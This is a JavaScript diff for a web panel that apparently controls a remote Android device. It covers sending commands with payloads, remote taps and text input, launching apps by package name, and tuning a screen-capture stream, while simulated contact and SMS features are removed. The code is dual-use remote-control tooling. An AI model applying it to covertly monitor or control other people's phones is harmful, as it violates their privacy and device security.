         return renderPhoneScreen();
       }
 
-      const contactCallId = target.getAttribute('data-contact-call');
-      if (contactCallId) {
-        const c = state.contacts.find((item) => item.id === contactCallId);
-        if (!c) return;
-        await logCallEntry({ name: c.name, phoneNumber: c.phoneNumber, type: 'outgoing', durationSec: 64 });
-        showPhoneToast('Dialed Contact', c.name);
-        return navigateTo('phone');
-      }
-
-      const contactMsgId = target.getAttribute('data-contact-msg');
-      if (contactMsgId) {
-        const c = state.contacts.find((item) => item.id === contactMsgId);
-        if (!c) return;
-        state.activeThreadPhone = c.phoneNumber;
-        return navigateTo('messages');
-      }
-
-      const contactFavId = target.getAttribute('data-contact-fav');
-      if (contactFavId) {
-        const c = state.contacts.find((item) => item.id === contactFavId);
-        if (c) return toggleContactFavorite(c);
-      }
-
-      const contactDelId = target.getAttribute('data-contact-del');
-      if (contactDelId) return deleteContactEntry(contactDelId);
-
       const appCat = target.getAttribute('data-app-cat');
       if (appCat) {
         state.appCategory = appCat;
         return renderPhoneScreen();
-      }
-
-      const toggleAppId = target.getAttribute('data-toggle-app');
-      if (toggleAppId) {
-        const a = state.apps.find((item) => item.id === toggleAppId);
-        if (a) return toggleAppEnabled(a);
-      }
-
-      const uninstallAppId = target.getAttribute('data-uninstall-app');
-      if (uninstallAppId) {
-        const a = state.apps.find((item) => item.id === uninstallAppId);
-        if (a) return uninstallAppEntry(a);
       }
     });
 
@@ -3612,77 +3450,29 @@ function wireStaticListeners() {
 
     viewport.addEventListener('input', (e) => {
       const target = e.target;
-      if (target.id === 'dialer-input') {
-        state.dialNumber = target.value.slice(0, 32);
-      } else if (target.id === 'input-contact-search') {
+      if (target.id === 'input-contact-search') {
         state.contactSearch = target.value;
         renderPhoneScreen();
       } else if (target.id === 'input-app-search') {
         state.appSearch = target.value;
         renderPhoneScreen();
-      }
-    });
-
-    viewport.addEventListener('change', async (e) => {
-      const target = e.target;
-      if (target.id === 'input-status-battery-range' && state.status) {
-        const next = Math.max(0, Math.min(100, Math.round(Number(target.value) || 0)));
-        await updateDeviceStatusFields({ batteryLevel: next });
-        showPhoneToast('Battery Updated', `${next}%`);
+      } else if (target.id === 'input-screen-delay-ms') {
+        state.screenFrameConfigDirty = true;
+        if (target.value !== '' && Number.isFinite(Number(target.value))) {
+          state.screenFrameDelayMs = clampFrameDelayMs(target.value);
+        }
+      } else if (target.id === 'input-screen-quality') {
+        state.screenFrameConfigDirty = true;
+        if (target.value !== '' && Number.isFinite(Number(target.value))) {
+          state.screenImageQuality = clampImageQuality(target.value);
+        }
       }
     });
 
     viewport.addEventListener('submit', async (e) => {
       e.preventDefault();
       const form = e.target;
-      if (form.id === 'form-reply-sms') {
-        const input = document.getElementById('input-sms-reply');
-        if (!input || !state.activeThreadPhone) return;
-        const body = input.value.trim();
-        if (!body) return;
-        input.value = '';
-        await sendSmsMessage({
-          senderName: '',
-          phoneNumber: state.activeThreadPhone,
-          body,
-          direction: 'outbound',
-        });
-      } else if (form.id === 'form-new-sms') {
-        const data = new FormData(form);
-        await sendSmsMessage({
-          senderName: data.get('senderName'),
-          phoneNumber: data.get('phoneNumber'),
-          body: data.get('body'),
-          direction: 'outbound',
-        });
-        state.activeThreadPhone = cleanText(data.get('phoneNumber'), 32);
-        state.showNewMessageForm = false;
-        renderPhoneScreen();
-      } else if (form.id === 'form-add-contact') {
-        const data = new FormData(form);
-        await addContactEntry({
-          name: data.get('name'),
-          phoneNumber: data.get('phoneNumber'),
-          email: data.get('email'),
-          company: data.get('company'),
-        });
-        state.showAddContactForm = false;
-        renderPhoneScreen();
-      } else if (form.id === 'form-install-app') {
-        const data = new FormData(form);
-        await installAppEntry({
-          name: data.get('name'),
-          packageName: data.get('packageName'),
-          version: data.get('version'),
-          sizeMb: data.get('sizeMb'),
-          category: data.get('category'),
-        });
-        state.showInstallAppForm = false;
-        renderPhoneScreen();
-      } else if (form.id === 'form-phone-device-name') {
-        const data = new FormData(form);
-        await saveDeviceName(data.get('deviceName'));
-      } else if (form.id === 'form-send-command') {
+      if (form.id === 'form-send-command') {
         const data = new FormData(form);
         await sendDeviceCommand({
           command: data.get('command'),
@@ -3690,28 +3480,18 @@ function wireStaticListeners() {
           payload: data.get('payload'),
         });
         form.reset();
-      } else if (form.id === 'form-status-update') {
-        const data = new FormData(form);
-        const fields = {
-          deviceName: cleanText(data.get('deviceName'), 64) || state.activeUid,
-          model: cleanText(data.get('model'), 64) || 'Android Device',
-          osVersion: cleanText(data.get('osVersion'), 32) || 'Android 15',
-          wifiName: cleanText(data.get('wifiName'), 64) || 'Wi-Fi',
-          temperatureC: Number(data.get('temperatureC')) || 31.4,
-          storageUsedGb: Math.max(0, Number(data.get('storageUsedGb')) || 0),
-          storageTotalGb: Math.max(1, Number(data.get('storageTotalGb')) || 128),
-          ramUsedGb: Math.max(0, Number(data.get('ramUsedGb')) || 0),
-          ramTotalGb: Math.max(1, Number(data.get('ramTotalGb')) || 12),
-          lastSeen: Date.now(),
-        };
-        await updateDeviceStatusFields(fields);
-        showPhoneToast('Status Saved', `${fields.deviceName} synced to RTDB`);
       } else if (form.id === 'form-screen-send-msg') {
         const input = document.getElementById('input-screen-msg');
         const textVal = cleanText(input?.value || '', 500);
         if (!textVal) return;
         if (input) input.value = '';
         void sendScreenTapControl({ action: 'text', text: textVal });
+      } else if (form.id === 'form-screen-frame-config') {
+        const delayInput = document.getElementById('input-screen-delay-ms');
+        const qualInput = document.getElementById('input-screen-quality');
+        const delayMs = delayInput?.value ?? state.screenFrameDelayMs;
+        const quality = qualInput?.value ?? state.screenImageQuality;
+        void sendScreenFrameConfig({ delayMs, quality });
       } else if (form.id === 'form-launch-app-pkg') {
         const input = document.getElementById('input-launch-pkg');
         const pkgVal = cleanText(input?.value || '', 160);
